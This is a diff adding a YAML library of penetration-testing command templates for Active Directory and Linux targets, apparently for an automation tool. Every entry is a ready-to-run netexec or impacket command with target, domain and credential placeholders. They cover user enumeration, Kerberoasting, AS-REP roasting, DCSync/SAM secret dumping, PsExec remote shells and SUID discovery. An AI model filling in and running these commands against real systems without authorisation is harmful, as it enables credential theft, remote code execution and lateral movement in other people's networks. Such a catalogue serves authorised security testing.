@@ -1,0 +1,68 @@
+- id: ad_enum_null_session_users
+  name: "Enumerate users via SMB null session"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/network-services-pentesting/pentesting-smb/index.html"
+  command: "nxc smb #{target} -u '' -p '' --users"
+  placeholders: [target]
+  notes: "Unauthenticated user enumeration where null sessions are allowed."
+
+- id: ad_enum_rid_brute
+  name: "RID brute force"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --rid-brute"
+  placeholders: [target, username, password]
+  notes: "Enumerate domain objects by RID with valid creds."
+
+- id: ad_enum_pass_pol
+  name: "Dump password policy"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --pass-pol"
+  placeholders: [target, username, password]
+
+- id: ad_cred_kerberoast
+  name: "Kerberoast (request TGS for SPNs)"
+  phase: credential_access
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/kerberoast.html"
+  command: "impacket-GetUserSPNs #{domain}/#{username}:#{password} -request"
+  placeholders: [domain, username, password]
+  notes: "Outputs crackable TGS hashes for accounts with SPNs."
+
+- id: ad_cred_asreproast
+  name: "AS-REP roast (no-preauth accounts)"
+  phase: credential_access
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/asreproast.html"
+  command: "impacket-GetNPUsers #{domain}/ -usersfile users.txt -no-pass"
+  placeholders: [domain]
+  notes: "Requires a users.txt wordlist in the working dir."
+
+- id: ad_cred_secretsdump
+  name: "Dump secrets (DCSync / SAM / LSA)"
+  phase: credential_access
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/dcsync.html"
+  command: "impacket-secretsdump #{domain}/#{username}:#{password}@#{target}"
+  placeholders: [domain, username, password, target]
+
+- id: lateral_psexec
+  name: "PsExec remote shell"
+  phase: lateral_movement
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/lateral-movement/psexec-and-winexec.html"
+  command: "impacket-psexec #{domain}/#{username}:#{password}@#{target}"
+  placeholders: [domain, username, password, target]
+
+- id: privesc_linux_suid
+  name: "Find SUID binaries (Linux privesc)"
+  phase: privilege_escalation
+  tool: shell
+  reference: "https://hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+  command: "nxc ssh #{target} -u #{username} -p #{password} -x 'find / -perm -4000 -type f 2>/dev/null'"
+  placeholders: [target, username, password]
+  notes: "Run over SSH; review SUID binaries against GTFOBins."
